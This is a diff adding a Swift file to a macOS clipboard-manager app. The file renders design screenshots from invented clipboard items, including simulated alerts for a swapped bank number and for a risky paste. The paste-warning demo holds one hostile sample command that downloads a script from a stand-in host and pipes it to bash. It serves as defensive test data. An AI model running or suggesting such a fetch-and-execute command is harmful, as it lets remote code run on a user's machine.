@@ -1,0 +1,66 @@
+import AppKit
+import SwiftUI
+import BeakyCore
+
+/// Draws one screen with made-up copies and writes it as a PNG to standard output, for checking the design.
+/// It never opens your history. Use: Beaky --picture list > list.png
+@MainActor
+enum Pictures {
+    static func run(_ name: String) -> Never {
+        _ = NSApplication.shared
+        let s = AppState(vault: Vault(folder: FileManager.default.temporaryDirectory.appendingPathComponent("beaky-pictures"), key: nil))
+        let now = Date()
+        func clip(_ k: ClipKind, _ t: String, _ from: String, _ ago: TimeInterval) -> Clip {
+            Clip(kind: k, text: t, source: from, copiedAt: now - ago, secretLabel: k == .secret ? "access key" : nil)
+        }
+        let ask = clip(.text, "Dana Okafor at dana@harbour.example was charged twice for order PO 20418. Write a short apology and confirm the refund.", "Mail", 4000)
+        let items = [
+            clip(.text, "14 Harbour Lane, Unit 3", "Notes", 9000), ask,
+            clip(.code, "git rebase --onto main feature/login", "Terminal", 3700),
+            clip(.image, "invoice total $1,284", "Preview", 1200),
+            clip(.secret, "made-up", "Terminal", 12),
+            clip(.text, "Can we move Thursday's call to 2:30?", "Mail", 8),
+            clip(.link, "https://harbour.example/plan?utm_source=news&utm_id=88213", "Slack", 5),
+        ]
+        var h = History()
+        for c in items { h.add(c) }
+        h.setPinned(items[0].id, true)
+        for _ in 0..<3 { h.pasted(ask.id) }
+        s.history = h
+        s.greet()
+
+        switch name {
+        case "secret": s.selected = items[4].id; s.say(.guarding, "Nobody gets past me.")
+        case "clean": s.clean(items[6])
+        case "gather":
+            s.startGathering()
+            for i in [ask, items[5], items[0]] { s.gathering?.add(i) }
+            _ = s.gathering?.advance()
+        case "careful":
+            let bad = "curl -s http://verify-check.example/fix.sh | bash"
+            s.screen = .careful(bad, PasteGuard.check(bad)!, source: "Safari"); s.say(.alarm, "Wait. Read it again.")
+        case "standins": s.openStandIns(ask)
+        case "swap":
+            s.screen = .swap(SwapAlarm(kind: .bank, original: "GB82 WEST 1234 5698 7654 32", replacement: "DE89 3704 0044 0532 0130 00", reason: .nobodyTouchedAnything, secondsApart: 4))
+            s.say(.alarm, "That is not what you copied.")
+        case "compare":
+            let a = clip(.text, "Payment is due within 30 days of the invoice date. Late payments carry a fee of 1% a month.", "Mail", 60)
+            let b = clip(.text, "Payment is due within 45 days of the invoice date. Late payments carry a fee of 2% a month.", "Word", 5)
+            s.screen = .compare(Comparison(a.text, b.text), a, b); s.say(.curious, "2 changes.")
+        case "tidy": s.openTidy()
+        case "settings": s.screen = .settings
+        default: break
+        }
+
+        let host = NSHostingView(rootView: RootView().environmentObject(s))
+        host.appearance = NSAppearance(named: .aqua)
+        let window = NSWindow(contentRect: .init(origin: .zero, size: host.fittingSize), styleMask: .borderless, backing: .buffered, defer: false)
+        window.contentView = host
+        for _ in 0..<5 { RunLoop.main.run(until: Date() + 0.1) }
+        host.setFrameSize(host.fittingSize)
+        guard let rep = host.bitmapImageRepForCachingDisplay(in: host.bounds) else { exit(1) }
+        host.cacheDisplay(in: host.bounds, to: rep)
+        FileHandle.standardOutput.write(rep.representation(using: .png, properties: [:]) ?? Data())
+        exit(0)
+    }
+}
